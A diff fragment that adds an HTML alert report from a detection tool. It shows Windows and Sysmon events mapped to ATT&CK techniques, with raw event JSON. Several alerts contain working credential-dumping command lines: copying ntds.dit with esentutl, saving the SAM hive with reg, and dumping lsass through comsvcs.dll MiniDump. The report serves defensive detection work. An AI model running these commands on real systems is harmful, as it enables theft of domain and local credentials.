+          },
+          {
+            &quot;@Name&quot;: &quot;Product Version&quot;,
+            &quot;#text&quot;: &quot;4.18.23110.3&quot;
+          },
+          {
+            &quot;@Name&quot;: &quot;Real-Time Protection&quot;,
+            &quot;#text&quot;: &quot;DISABLED&quot;
+          }
+        ]
+      }
+    }
+  }
+]</pre></details>
+</article>
+<article class="alert high">
+  <div class="head">
+    <span class="chip high">High</span>
+    <span class="rule-id">ALT-0011 · WH-014</span>
+    <h3>Account added to a privileged group</h3>
+  </div>
+  <div class="grid">
+    <div><div class="k">First event</div><div class="v mono nowrap">2026-12-19 09:45:10 UTC</div></div>
+    <div><div class="k">Host</div><div class="v mono">DC-01</div></div>
+    <div><div class="k">User</div><div class="v mono">a.hassan</div></div>
+    <div><div class="k">Technique</div><div class="v"><a href="https://attack.mitre.org/techniques/T1098/">T1098 Account Manipulation</a></div></div>
+  </div>
+  <p class="desc">A member was added to a group that grants administrative rights. Combined with the account creation rule this is the usual &quot;create an operator, give it the keys&quot; pair.</p>
+  
+  <ul class="refs"><li><a href="https://attack.mitre.org/techniques/T1098/">https://attack.mitre.org/techniques/T1098/</a></li><li><a href="https://learn.microsoft.com/en-us/windows/security/threat-protection/auditing/event-4728">https://learn.microsoft.com/en-us/windows/security/threat-protection/auditing/event-4728</a></li></ul>
+  <div class="event-table"><table class="data"><thead><tr><th>Time</th><th>EventID</th><th>TargetUserName</th></tr></thead><tbody><tr><td class="mono">2026-12-19 09:45:10 UTC</td><td>4728</td><td>Administrators</td></tr></tbody></table></div>
+  <details><summary>Raw event data (1 event)</summary><pre>[
+  {
+    &quot;Event&quot;: {
+      &quot;System&quot;: {
+        &quot;Provider&quot;: {
+          &quot;@Name&quot;: &quot;Microsoft-Windows-Security-Auditing&quot;,
+          &quot;@Guid&quot;: &quot;{54849625-5478-4994-a5ba-3e3b0328c30d}&quot;
+        },
+        &quot;EventID&quot;: 4728,
+        &quot;Version&quot;: 2,
+        &quot;Level&quot;: 4,
+        &quot;Task&quot;: 13826,
+        &quot;Opcode&quot;: 0,
+        &quot;Keywords&quot;: &quot;0x8020000000000000&quot;,
+        &quot;TimeCreated&quot;: {
+          &quot;@SystemTime&quot;: &quot;2026-12-19T09:45:10.336Z&quot;
+        },
+        &quot;EventRecordID&quot;: 4120,
+        &quot;Channel&quot;: &quot;Security&quot;,
+        &quot;Computer&quot;: &quot;DC-01&quot;,
+        &quot;Security&quot;: {
+          &quot;@UserID&quot;: &quot;S-1-5-18&quot;
+        }
+      },
+      &quot;EventData&quot;: {
+        &quot;Data&quot;: [
+          {
+            &quot;@Name&quot;: &quot;MemberName&quot;,
+            &quot;#text&quot;: &quot;CN=Support,CN=Users,DC=corp,DC=local&quot;
+          },
+          {
+            &quot;@Name&quot;: &quot;MemberSid&quot;,
+            &quot;#text&quot;: &quot;S-1-5-21-8842-1104-2210&quot;
+          },
+          {
+            &quot;@Name&quot;: &quot;TargetUserName&quot;,
+            &quot;#text&quot;: &quot;Administrators&quot;
+          },
+          {
+            &quot;@Name&quot;: &quot;TargetDomainName&quot;,
+            &quot;#text&quot;: &quot;BUILTIN&quot;
+          },
+          {
+            &quot;@Name&quot;: &quot;SubjectUserSid&quot;,
+            &quot;#text&quot;: &quot;S-1-5-21-8842-1104-1104&quot;
+          },
+          {
+            &quot;@Name&quot;: &quot;SubjectUserName&quot;,
+            &quot;#text&quot;: &quot;a.hassan&quot;
+          },
+          {
+            &quot;@Name&quot;: &quot;SubjectDomainName&quot;,
+            &quot;#text&quot;: &quot;CORP&quot;
+          },
+          {
+            &quot;@Name&quot;: &quot;SubjectLogonId&quot;,
+            &quot;#text&quot;: &quot;0x4a1c2&quot;
+          },
+          {
+            &quot;@Name&quot;: &quot;PrivilegeList&quot;,
+            &quot;#text&quot;: &quot;-&quot;
+          }
+        ]
+      }
+    }
+  }
+]</pre></details>
+</article>
+<article class="alert high">
+  <div class="head">
+    <span class="chip high">High</span>
+    <span class="rule-id">ALT-0012 · WH-013</span>
+    <h3>Local user account created</h3>
+  </div>
+  <div class="grid">
+    <div><div class="k">First event</div><div class="v mono nowrap">2026-12-19 09:44:03 UTC</div></div>
+    <div><div class="k">Host</div><div class="v mono">DC-01</div></div>
+    <div><div class="k">User</div><div class="v mono">a.hassan</div></div>
+    <div><div class="k">Technique</div><div class="v"><a href="https://attack.mitre.org/techniques/T1136/001/">T1136.001 Create Account: Local Account</a></div></div>
+  </div>
+  <p class="desc">A new local account was created. Machine accounts (names ending in $) are excluded because domain joins create them all the time; anything else deserves a look at who created it.</p>
+  
+  <ul class="refs"><li><a href="https://attack.mitre.org/techniques/T1136/001/">https://attack.mitre.org/techniques/T1136/001/</a></li><li><a href="https://learn.microsoft.com/en-us/windows/security/threat-protection/auditing/event-4720">https://learn.microsoft.com/en-us/windows/security/threat-protection/auditing/event-4720</a></li></ul>
+  <div class="event-table"><table class="data"><thead><tr><th>Time</th><th>EventID</th><th>TargetUserName</th></tr></thead><tbody><tr><td class="mono">2026-12-19 09:44:03 UTC</td><td>4720</td><td>svc_support</td></tr></tbody></table></div>
+  <details><summary>Raw event data (1 event)</summary><pre>[
+  {
+    &quot;Event&quot;: {
+      &quot;System&quot;: {
+        &quot;Provider&quot;: {
+          &quot;@Name&quot;: &quot;Microsoft-Windows-Security-Auditing&quot;,
+          &quot;@Guid&quot;: &quot;{54849625-5478-4994-a5ba-3e3b0328c30d}&quot;
+        },
+        &quot;EventID&quot;: 4720,
+        &quot;Version&quot;: 2,
+        &quot;Level&quot;: 4,
+        &quot;Task&quot;: 13824,
+        &quot;Opcode&quot;: 0,
+        &quot;Keywords&quot;: &quot;0x8020000000000000&quot;,
+        &quot;TimeCreated&quot;: {
+          &quot;@SystemTime&quot;: &quot;2026-12-19T09:44:03.815Z&quot;
+        },
+        &quot;EventRecordID&quot;: 4118,
+        &quot;Channel&quot;: &quot;Security&quot;,
+        &quot;Computer&quot;: &quot;DC-01&quot;,
+        &quot;Security&quot;: {
+          &quot;@UserID&quot;: &quot;S-1-5-18&quot;
+        }
+      },
+      &quot;EventData&quot;: {
+        &quot;Data&quot;: [
+          {
+            &quot;@Name&quot;: &quot;TargetUserName&quot;,
+            &quot;#text&quot;: &quot;svc_support&quot;
+          },
+          {
+            &quot;@Name&quot;: &quot;TargetDomainName&quot;,
+            &quot;#text&quot;: &quot;CORP&quot;
+          },
+          {
+            &quot;@Name&quot;: &quot;TargetSid&quot;,
+            &quot;#text&quot;: &quot;S-1-5-21-8842-1104-2210&quot;
+          },
+          {
+            &quot;@Name&quot;: &quot;SubjectUserSid&quot;,
+            &quot;#text&quot;: &quot;S-1-5-21-8842-1104-1104&quot;
+          },
+          {
+            &quot;@Name&quot;: &quot;SubjectUserName&quot;,
+            &quot;#text&quot;: &quot;a.hassan&quot;
+          },
+          {
+            &quot;@Name&quot;: &quot;SubjectDomainName&quot;,
+            &quot;#text&quot;: &quot;CORP&quot;
+          },
+          {
+            &quot;@Name&quot;: &quot;SubjectLogonId&quot;,
+            &quot;#text&quot;: &quot;0x4a1c2&quot;
+          },
+          {
+            &quot;@Name&quot;: &quot;SamAccountName&quot;,
+            &quot;#text&quot;: &quot;svc_support&quot;
+          },
+          {
+            &quot;@Name&quot;: &quot;DisplayName&quot;,
+            &quot;#text&quot;: &quot;Support&quot;
+          },
+          {
+            &quot;@Name&quot;: &quot;UserPrincipalName&quot;,
+            &quot;#text&quot;: &quot;-&quot;
+          },
+          {
+            &quot;@Name&quot;: &quot;HomeDirectory&quot;,
+            &quot;#text&quot;: &quot;-&quot;
+          },
+          {
+            &quot;@Name&quot;: &quot;PasswordLastSet&quot;,
+            &quot;#text&quot;: &quot;19/12/2026 09:44:03&quot;
+          }
+        ]
+      }
+    }
+  }
+]</pre></details>
+</article>
+<article class="alert high">
+  <div class="head">
+    <span class="chip high">High</span>
+    <span class="rule-id">ALT-0013 · WH-008</span>
+    <h3>New service installed outside the system directories</h3>
+  </div>
+  <div class="grid">
+    <div><div class="k">First event</div><div class="v mono nowrap">2026-12-19 09:41:20 UTC</div></div>
+    <div><div class="k">Host</div><div class="v mono">SRV-APP-02</div></div>
+    <div><div class="k">User</div><div class="v mono">-</div></div>
+    <div><div class="k">Technique</div><div class="v"><a href="https://attack.mitre.org/techniques/T1543/003/">T1543.003 Create or Modify System Process: Windows Service</a></div></div>
+  </div>
+  <p class="desc">The service control manager installed a service whose binary sits outside Windows\System32, SysWOW64 and Program Files. Legitimate installers normally land in one of those; a binary in AppData, Temp or ProgramData is the classic service-based backdoor.</p>
+  
+  <ul class="refs"><li><a href="https://attack.mitre.org/techniques/T1543/003/">https://attack.mitre.org/techniques/T1543/003/</a></li><li><a href="https://learn.microsoft.com/en-us/windows-server/security/windows-services/security-guidelines-for-disabling-system-services-in-windows-server">https://learn.microsoft.com/en-us/windows-server/security/windows-services/security-guidelines-for-disabling-system-services-in-windows-server</a></li></ul>
+  <div class="event-table"><table class="data"><thead><tr><th>Time</th><th>EventID</th><th>ImagePath</th></tr></thead><tbody><tr><td class="mono">2026-12-19 09:41:20 UTC</td><td>7045</td><td>C:\ProgramData\WinUpdateSvc\svc.exe -service</td></tr></tbody></table></div>
+  <details><summary>Raw event data (1 event)</summary><pre>[
+  {
+    &quot;Event&quot;: {
+      &quot;System&quot;: {
+        &quot;Provider&quot;: {
+          &quot;@Name&quot;: &quot;Service Control Manager&quot;,
+          &quot;@Guid&quot;: &quot;{555908d1-a6d7-4695-8e1e-26931d2012f4}&quot;
+        },
+        &quot;EventID&quot;: 7045,
+        &quot;Version&quot;: 0,
+        &quot;Level&quot;: 4,
+        &quot;Task&quot;: 0,
+        &quot;Opcode&quot;: 0,
+        &quot;Keywords&quot;: &quot;0x8080000000000000&quot;,
+        &quot;TimeCreated&quot;: {
+          &quot;@SystemTime&quot;: &quot;2026-12-19T09:41:20.700Z&quot;
+        },
+        &quot;EventRecordID&quot;: 4116,
+        &quot;Channel&quot;: &quot;System&quot;,
+        &quot;Computer&quot;: &quot;SRV-APP-02&quot;,
+        &quot;Security&quot;: {
+          &quot;@UserID&quot;: &quot;S-1-5-18&quot;
+        }
+      },
+      &quot;EventData&quot;: {
+        &quot;Data&quot;: [
+          {
+            &quot;@Name&quot;: &quot;ServiceName&quot;,
+            &quot;#text&quot;: &quot;WinUpdateSvc&quot;
+          },
+          {
+            &quot;@Name&quot;: &quot;ImagePath&quot;,
+            &quot;#text&quot;: &quot;C:\\ProgramData\\WinUpdateSvc\\svc.exe -service&quot;
+          },
+          {
+            &quot;@Name&quot;: &quot;ServiceType&quot;,
+            &quot;#text&quot;: &quot;user mode service&quot;
+          },
+          {
+            &quot;@Name&quot;: &quot;StartType&quot;,
+            &quot;#text&quot;: &quot;auto start&quot;
+          }
+        ]
+      }
+    }
+  }
+]</pre></details>
+</article>
+<article class="alert high">
+  <div class="head">
+    <span class="chip high">High</span>
+    <span class="rule-id">ALT-0014 · WH-006</span>
+    <h3>Local credential hive or NTDS copy</h3>
+  </div>
+  <div class="grid">
+    <div><div class="k">First event</div><div class="v mono nowrap">2026-12-19 09:34:02 UTC</div></div>
+    <div><div class="k">Host</div><div class="v mono">WS-FIN-07</div></div>
+    <div><div class="k">User</div><div class="v mono">CORP\a.hassan</div></div>
+    <div><div class="k">Technique</div><div class="v"><a href="https://attack.mitre.org/techniques/T1003/002/">T1003.002 OS Credential Dumping: Security Account Manager</a></div></div>
+  </div>
+  <p class="desc">SAM, SECURITY or SYSTEM was saved out of the registry, or the domain database was copied. Both give an attacker hashes they can crack offline.</p>
+  
+  <ul class="refs"><li><a href="https://attack.mitre.org/techniques/T1003/002/">https://attack.mitre.org/techniques/T1003/002/</a></li><li><a href="https://learn.microsoft.com/en-us/troubleshoot/windows-server/identity/ntdsutil-active-directory">https://learn.microsoft.com/en-us/troubleshoot/windows-server/identity/ntdsutil-active-directory</a></li></ul>
+  <div class="event-table"><table class="data"><thead><tr><th>Time</th><th>EventID</th><th>CommandLine</th></tr></thead><tbody><tr><td class="mono">2026-12-19 09:34:02 UTC</td><td>1</td><td>esentutl.exe /y C:\Windows\NTDS\ntds.dit /d C:\Windows\Temp\ntds.dit /o</td></tr></tbody></table></div>
+  <details><summary>Raw event data (1 event)</summary><pre>[
+  {
+    &quot;Event&quot;: {
+      &quot;System&quot;: {
+        &quot;Provider&quot;: {
+          &quot;@Name&quot;: &quot;Microsoft-Windows-Sysmon&quot;,
+          &quot;@Guid&quot;: &quot;{5770385f-c22a-43e0-bf4c-06f5698ffbd9}&quot;
+        },
+        &quot;EventID&quot;: 1,
+        &quot;Version&quot;: 5,
+        &quot;Level&quot;: 4,
+        &quot;Task&quot;: 1,
+        &quot;Opcode&quot;: 0,
+        &quot;Keywords&quot;: &quot;0x8000000000000000&quot;,
+        &quot;TimeCreated&quot;: {
+          &quot;@SystemTime&quot;: &quot;2026-12-19T09:34:02.118Z&quot;
+        },
+        &quot;EventRecordID&quot;: 4113,
+        &quot;Channel&quot;: &quot;Microsoft-Windows-Sysmon/Operational&quot;,
+        &quot;Computer&quot;: &quot;WS-FIN-07&quot;,
+        &quot;Security&quot;: {
+          &quot;@UserID&quot;: &quot;S-1-5-18&quot;
+        }
+      },
+      &quot;EventData&quot;: {
+        &quot;Data&quot;: [
+          {
+            &quot;@Name&quot;: &quot;RuleName&quot;,
+            &quot;#text&quot;: &quot;-&quot;
+          },
+          {
+            &quot;@Name&quot;: &quot;UtcTime&quot;,
+            &quot;#text&quot;: &quot;2026-12-19 09:34:02.118&quot;
+          },
+          {
+            &quot;@Name&quot;: &quot;ProcessGuid&quot;,
+            &quot;#text&quot;: &quot;{c1a9f0a0-6122-6d2a-0000-0010a1b2c3d4}&quot;
+          },
+          {
+            &quot;@Name&quot;: &quot;ProcessId&quot;,
+            &quot;#text&quot;: &quot;6122&quot;
+          },
+          {
+            &quot;@Name&quot;: &quot;Image&quot;,
+            &quot;#text&quot;: &quot;C:\\Windows\\System32\\esentutl.exe&quot;
+          },
+          {
+            &quot;@Name&quot;: &quot;FileVersion&quot;,
+            &quot;#text&quot;: &quot;10.0.19041.1&quot;
+          },
+          {
+            &quot;@Name&quot;: &quot;Description&quot;,
+            &quot;#text&quot;: &quot;C:\\Windows\\System32\\esentutl.exe&quot;
+          },
+          {
+            &quot;@Name&quot;: &quot;Product&quot;,
+            &quot;#text&quot;: &quot;Microsoft Windows Operating System&quot;
+          },
+          {
+            &quot;@Name&quot;: &quot;Company&quot;,
+            &quot;#text&quot;: &quot;Microsoft Corporation&quot;
+          },
+          {
+            &quot;@Name&quot;: &quot;OriginalFileName&quot;,
+            &quot;#text&quot;: &quot;C:\\Windows\\System32\\esentutl.exe&quot;
+          },
+          {
+            &quot;@Name&quot;: &quot;CommandLine&quot;,
+            &quot;#text&quot;: &quot;esentutl.exe /y C:\\Windows\\NTDS\\ntds.dit /d C:\\Windows\\Temp\\ntds.dit /o&quot;
+          },
+          {
+            &quot;@Name&quot;: &quot;CurrentDirectory&quot;,
+            &quot;#text&quot;: &quot;C:\\Windows\\system32\\\\&quot;
+          },
+          {
+            &quot;@Name&quot;: &quot;User&quot;,
+            &quot;#text&quot;: &quot;CORP\\a.hassan&quot;
+          },
+          {
+            &quot;@Name&quot;: &quot;LogonGuid&quot;,
+            &quot;#text&quot;: &quot;{c1a9f0a0-1111-6d2a-0000-0020e1f2a3b4}&quot;
+          },
+          {
+            &quot;@Name&quot;: &quot;LogonId&quot;,
+            &quot;#text&quot;: &quot;0x3e7&quot;
+          },
+          {
+            &quot;@Name&quot;: &quot;TerminalSessionId&quot;,
+            &quot;#text&quot;: &quot;1&quot;
+          },
+          {
+            &quot;@Name&quot;: &quot;IntegrityLevel&quot;,
+            &quot;#text&quot;: &quot;Medium&quot;
+          },
+          {
+            &quot;@Name&quot;: &quot;Hashes&quot;,
+            &quot;#text&quot;: &quot;SHA256=9F1B0D1B7C1C4A4E7A3D1B1A5C8E6F2D4B9A0C3E5F7A1B2C3D4E5F60718293A4&quot;
+          },
+          {
+            &quot;@Name&quot;: &quot;ParentProcessGuid&quot;,
+            &quot;#text&quot;: &quot;{c1a9f0a0-6123-6d2a-0000-0010a1b2c3d4}&quot;
+          },
+          {
+            &quot;@Name&quot;: &quot;ParentProcessId&quot;,
+            &quot;#text&quot;: &quot;6123&quot;
+          },
+          {
+            &quot;@Name&quot;: &quot;ParentImage&quot;,
+            &quot;#text&quot;: &quot;C:\\Windows\\System32\\cmd.exe&quot;
+          },
+          {
+            &quot;@Name&quot;: &quot;ParentCommandLine&quot;,
+            &quot;#text&quot;: &quot;\&quot;cmd.exe\&quot; /c esentutl /y C:\\Windows\\NTDS\\ntds.dit /d C:\\Windows\\Temp\\ntds.dit /o&quot;
+          },
+          {
+            &quot;@Name&quot;: &quot;ParentUser&quot;,
+            &quot;#text&quot;: &quot;CORP\\a.hassan&quot;
+          }
+        ]
+      }
+    }
+  }
+]</pre></details>
+</article>
+<article class="alert high">
+  <div class="head">
+    <span class="chip high">High</span>
+    <span class="rule-id">ALT-0015 · WH-006</span>
+    <h3>Local credential hive or NTDS copy</h3>
+  </div>
+  <div class="grid">
+    <div><div class="k">First event</div><div class="v mono nowrap">2026-12-19 09:33:40 UTC</div></div>
+    <div><div class="k">Host</div><div class="v mono">WS-FIN-07</div></div>
+    <div><div class="k">User</div><div class="v mono">CORP\a.hassan</div></div>
+    <div><div class="k">Technique</div><div class="v"><a href="https://attack.mitre.org/techniques/T1003/002/">T1003.002 OS Credential Dumping: Security Account Manager</a></div></div>
+  </div>
+  <p class="desc">SAM, SECURITY or SYSTEM was saved out of the registry, or the domain database was copied. Both give an attacker hashes they can crack offline.</p>
+  
+  <ul class="refs"><li><a href="https://attack.mitre.org/techniques/T1003/002/">https://attack.mitre.org/techniques/T1003/002/</a></li><li><a href="https://learn.microsoft.com/en-us/troubleshoot/windows-server/identity/ntdsutil-active-directory">https://learn.microsoft.com/en-us/troubleshoot/windows-server/identity/ntdsutil-active-directory</a></li></ul>
+  <div class="event-table"><table class="data"><thead><tr><th>Time</th><th>EventID</th><th>CommandLine</th></tr></thead><tbody><tr><td class="mono">2026-12-19 09:33:40 UTC</td><td>1</td><td>reg.exe save hklm\sam C:\Windows\Temp\sam.save</td></tr></tbody></table></div>
+  <details><summary>Raw event data (1 event)</summary><pre>[
+  {
+    &quot;Event&quot;: {
+      &quot;System&quot;: {
+        &quot;Provider&quot;: {
+          &quot;@Name&quot;: &quot;Microsoft-Windows-Sysmon&quot;,
+          &quot;@Guid&quot;: &quot;{5770385f-c22a-43e0-bf4c-06f5698ffbd9}&quot;
+        },
+        &quot;EventID&quot;: 1,
+        &quot;Version&quot;: 5,
+        &quot;Level&quot;: 4,
+        &quot;Task&quot;: 1,
+        &quot;Opcode&quot;: 0,
+        &quot;Keywords&quot;: &quot;0x8000000000000000&quot;,
+        &quot;TimeCreated&quot;: {
+          &quot;@SystemTime&quot;: &quot;2026-12-19T09:33:40.905Z&quot;
+        },
+        &quot;EventRecordID&quot;: 4112,
+        &quot;Channel&quot;: &quot;Microsoft-Windows-Sysmon/Operational&quot;,
+        &quot;Computer&quot;: &quot;WS-FIN-07&quot;,
+        &quot;Security&quot;: {
+          &quot;@UserID&quot;: &quot;S-1-5-18&quot;
+        }
+      },
+      &quot;EventData&quot;: {
+        &quot;Data&quot;: [
+          {
+            &quot;@Name&quot;: &quot;RuleName&quot;,
+            &quot;#text&quot;: &quot;-&quot;
+          },
+          {
+            &quot;@Name&quot;: &quot;UtcTime&quot;,
+            &quot;#text&quot;: &quot;2026-12-19 09:33:40.905&quot;
+          },
+          {
+            &quot;@Name&quot;: &quot;ProcessGuid&quot;,
+            &quot;#text&quot;: &quot;{c1a9f0a0-6120-6d2a-0000-0010a1b2c3d4}&quot;
+          },
+          {
+            &quot;@Name&quot;: &quot;ProcessId&quot;,
+            &quot;#text&quot;: &quot;6120&quot;
+          },
+          {
+            &quot;@Name&quot;: &quot;Image&quot;,
+            &quot;#text&quot;: &quot;C:\\Windows\\System32\\reg.exe&quot;
+          },
+          {
+            &quot;@Name&quot;: &quot;FileVersion&quot;,
+            &quot;#text&quot;: &quot;10.0.19041.1&quot;
+          },
+          {
+            &quot;@Name&quot;: &quot;Description&quot;,
+            &quot;#text&quot;: &quot;C:\\Windows\\System32\\reg.exe&quot;
+          },
+          {
+            &quot;@Name&quot;: &quot;Product&quot;,
+            &quot;#text&quot;: &quot;Microsoft Windows Operating System&quot;
+          },
+          {
+            &quot;@Name&quot;: &quot;Company&quot;,
+            &quot;#text&quot;: &quot;Microsoft Corporation&quot;
+          },
+          {
+            &quot;@Name&quot;: &quot;OriginalFileName&quot;,
+            &quot;#text&quot;: &quot;C:\\Windows\\System32\\reg.exe&quot;
+          },
+          {
+            &quot;@Name&quot;: &quot;CommandLine&quot;,
+            &quot;#text&quot;: &quot;reg.exe save hklm\\sam C:\\Windows\\Temp\\sam.save&quot;
+          },
+          {
+            &quot;@Name&quot;: &quot;CurrentDirectory&quot;,
+            &quot;#text&quot;: &quot;C:\\Windows\\system32\\\\&quot;
+          },
+          {
+            &quot;@Name&quot;: &quot;User&quot;,
+            &quot;#text&quot;: &quot;CORP\\a.hassan&quot;
+          },
+          {
+            &quot;@Name&quot;: &quot;LogonGuid&quot;,
+            &quot;#text&quot;: &quot;{c1a9f0a0-1111-6d2a-0000-0020e1f2a3b4}&quot;
+          },
+          {
+            &quot;@Name&quot;: &quot;LogonId&quot;,
+            &quot;#text&quot;: &quot;0x3e7&quot;
+          },
+          {
+            &quot;@Name&quot;: &quot;TerminalSessionId&quot;,
+            &quot;#text&quot;: &quot;1&quot;
+          },
+          {
+            &quot;@Name&quot;: &quot;IntegrityLevel&quot;,
+            &quot;#text&quot;: &quot;Medium&quot;
+          },
+          {
+            &quot;@Name&quot;: &quot;Hashes&quot;,
+            &quot;#text&quot;: &quot;SHA256=9F1B0D1B7C1C4A4E7A3D1B1A5C8E6F2D4B9A0C3E5F7A1B2C3D4E5F60718293A4&quot;
+          },
+          {
+            &quot;@Name&quot;: &quot;ParentProcessGuid&quot;,
+            &quot;#text&quot;: &quot;{c1a9f0a0-6121-6d2a-0000-0010a1b2c3d4}&quot;
+          },
+          {
+            &quot;@Name&quot;: &quot;ParentProcessId&quot;,
+            &quot;#text&quot;: &quot;6121&quot;
+          },
+          {
+            &quot;@Name&quot;: &quot;ParentImage&quot;,
+            &quot;#text&quot;: &quot;C:\\Windows\\System32\\cmd.exe&quot;
+          },
+          {
+            &quot;@Name&quot;: &quot;ParentCommandLine&quot;,
+            &quot;#text&quot;: &quot;\&quot;cmd.exe\&quot; /c reg save hklm\\sam C:\\Windows\\Temp\\sam.save&quot;
+          },
+          {
+            &quot;@Name&quot;: &quot;ParentUser&quot;,
+            &quot;#text&quot;: &quot;CORP\\a.hassan&quot;
+          }
+        ]
+      }
+    }
+  }
+]</pre></details>
+</article>
+<article class="alert high">
+  <div class="head">
+    <span class="chip high">High</span>
+    <span class="rule-id">ALT-0016 · WH-003</span>
+    <h3>Signed binary proxy execution (mshta, regsvr32, rundll32, certutil)</h3>
+  </div>
+  <div class="grid">
+    <div><div class="k">First event</div><div class="v mono nowrap">2026-12-19 09:32:15 UTC</div></div>
+    <div><div class="k">Host</div><div class="v mono">WS-FIN-07</div></div>
+    <div><div class="k">User</div><div class="v mono">CORP\a.hassan</div></div>
+    <div><div class="k">Technique</div><div class="v"><a href="https://attack.mitre.org/techniques/T1218/">T1218 System Binary Proxy Execution</a></div></div>
+  </div>
+  <p class="desc">A Microsoft-signed binary was used to launch content from a URL or an inline script. These &quot;living off the land&quot; binaries run code that the application allow-list already trusts.</p>
+  
+  <ul class="refs"><li><a href="https://attack.mitre.org/techniques/T1218/">https://attack.mitre.org/techniques/T1218/</a></li><li><a href="https://lolbas-project.github.io/">https://lolbas-project.github.io/</a></li></ul>
+  <div class="event-table"><table class="data"><thead><tr><th>Time</th><th>EventID</th><th>CommandLine</th></tr></thead><tbody><tr><td class="mono">2026-12-19 09:32:15 UTC</td><td>1</td><td>rundll32.exe C:\Windows\System32\comsvcs.dll, MiniDump 636 C:\Windows\Temp\lsass.dmp full</td></tr></tbody></table></div>
+  <details><summary>Raw event data (1 event)</summary><pre>[
+  {
+    &quot;Event&quot;: {
+      &quot;System&quot;: {
+        &quot;Provider&quot;: {
+          &quot;@Name&quot;: &quot;Microsoft-Windows-Sysmon&quot;,
+          &quot;@Guid&quot;: &quot;{5770385f-c22a-43e0-bf4c-06f5698ffbd9}&quot;
+        },
+        &quot;EventID&quot;: 1,
+        &quot;Version&quot;: 5,
+        &quot;Level&quot;: 4,
+        &quot;Task&quot;: 1,
+        &quot;Opcode&quot;: 0,
+        &quot;Keywords&quot;: &quot;0x8000000000000000&quot;,
+        &quot;TimeCreated&quot;: {
+          &quot;@SystemTime&quot;: &quot;2026-12-19T09:32:15.330Z&quot;
+        },
+        &quot;EventRecordID&quot;: 4111,
+        &quot;Channel&quot;: &quot;Microsoft-Windows-Sysmon/Operational&quot;,
+        &quot;Computer&quot;: &quot;WS-FIN-07&quot;,
+        &quot;Security&quot;: {
+          &quot;@UserID&quot;: &quot;S-1-5-18&quot;
+        }
+      },
+      &quot;EventData&quot;: {
+        &quot;Data&quot;: [
+          {
+            &quot;@Name&quot;: &quot;RuleName&quot;,
+            &quot;#text&quot;: &quot;-&quot;
+          },
+          {
+            &quot;@Name&quot;: &quot;UtcTime&quot;,
+            &quot;#text&quot;: &quot;2026-12-19 09:32:15.330&quot;
+          },
+          {
+            &quot;@Name&quot;: &quot;ProcessGuid&quot;,
+            &quot;#text&quot;: &quot;{c1a9f0a0-6118-6d2a-0000-0010a1b2c3d4}&quot;
+          },
+          {
+            &quot;@Name&quot;: &quot;ProcessId&quot;,
+            &quot;#text&quot;: &quot;6118&quot;
+          },
+          {
+            &quot;@Name&quot;: &quot;Image&quot;,
+            &quot;#text&quot;: &quot;C:\\Windows\\System32\\rundll32.exe&quot;
+          },
+          {
+            &quot;@Name&quot;: &quot;FileVersion&quot;,
+            &quot;#text&quot;: &quot;10.0.19041.1&quot;
+          },
+          {
+            &quot;@Name&quot;: &quot;Description&quot;,
+            &quot;#text&quot;: &quot;C:\\Windows\\System32\\rundll32.exe&quot;
+          },
+          {
+            &quot;@Name&quot;: &quot;Product&quot;,
+            &quot;#text&quot;: &quot;Microsoft Windows Operating System&quot;
+          },
+          {
+            &quot;@Name&quot;: &quot;Company&quot;,
+            &quot;#text&quot;: &quot;Microsoft Corporation&quot;
+          },
+          {
+            &quot;@Name&quot;: &quot;OriginalFileName&quot;,
+            &quot;#text&quot;: &quot;C:\\Windows\\System32\\rundll32.exe&quot;
+          },
+          {
+            &quot;@Name&quot;: &quot;CommandLine&quot;,
+            &quot;#text&quot;: &quot;rundll32.exe C:\\Windows\\System32\\comsvcs.dll, MiniDump 636 C:\\Windows\\Temp\\lsass.dmp full&quot;
+          },
+          {
+            &quot;@Name&quot;: &quot;CurrentDirectory&quot;,
+            &quot;#text&quot;: &quot;C:\\Windows\\system32\\\\&quot;
+          },
+          {
+            &quot;@Name&quot;: &quot;User&quot;,
+            &quot;#text&quot;: &quot;CORP\\a.hassan&quot;
+          },
+          {
+            &quot;@Name&quot;: &quot;LogonGuid&quot;,
+            &quot;#text&quot;: &quot;{c1a9f0a0-1111-6d2a-0000-0020e1f2a3b4}&quot;
+          },
+          {
+            &quot;@Name&quot;: &quot;LogonId&quot;,
+            &quot;#text&quot;: &quot;0x3e7&quot;
+          },
+          {
+            &quot;@Name&quot;: &quot;TerminalSessionId&quot;,
+            &quot;#text&quot;: &quot;1&quot;
+          },
+          {
+            &quot;@Name&quot;: &quot;IntegrityLevel&quot;,
+            &quot;#text&quot;: &quot;Medium&quot;
+          },
+          {
+            &quot;@Name&quot;: &quot;Hashes&quot;,
+            &quot;#text&quot;: &quot;SHA256=9F1B0D1B7C1C4A4E7A3D1B1A5C8E6F2D4B9A0C3E5F7A1B2C3D4E5F60718293A4&quot;
+          },
+          {
+            &quot;@Name&quot;: &quot;ParentProcessGuid&quot;,
+            &quot;#text&quot;: &quot;{c1a9f0a0-6119-6d2a-0000-0010a1b2c3d4}&quot;
+          },
+          {
+            &quot;@Name&quot;: &quot;ParentProcessId&quot;,
+            &quot;#text&quot;: &quot;6119&quot;
+          },
+          {
+            &quot;@Name&quot;: &quot;ParentImage&quot;,
+            &quot;#text&quot;: &quot;C:\\Windows\\System32\\cmd.exe&quot;
+          },
+          {
+            &quot;@Name&quot;: &quot;ParentCommandLine&quot;,
+            &quot;#text&quot;: &quot;\&quot;cmd.exe\&quot; /c rundll32 comsvcs.dll, MiniDump 636 C:\\Windows\\Temp\\lsass.dmp full&quot;
+          },
+          {
+            &quot;@Name&quot;: &quot;ParentUser&quot;,
+            &quot;#text&quot;: &quot;CORP\\a.hassan&quot;
+          }
+        ]
+      }
+    }
+  }
+]</pre></details>
+</article>
+<article class="alert high">
+  <div class="head">
+    <span class="chip high">High</span>
+    <span class="rule-id">ALT-0017 · WH-003</span>
+    <h3>Signed binary proxy execution (mshta, regsvr32, rundll32, certutil)</h3>
+  </div>
+  <div class="grid">
+    <div><div class="k">First event</div><div class="v mono nowrap">2026-12-19 09:16:02 UTC</div></div>
+    <div><div class="k">Host</div><div class="v mono">WS-FIN-07</div></div>
+    <div><div class="k">User</div><div class="v mono">CORP\a.hassan</div></div>
+    <div><div class="k">Technique</div><div class="v"><a href="https://attack.mitre.org/techniques/T1218/">T1218 System Binary Proxy Execution</a></div></div>
+  </div>
+  <p class="desc">A Microsoft-signed binary was used to launch content from a URL or an inline script. These &quot;living off the land&quot; binaries run code that the application allow-list already trusts.</p>
+  
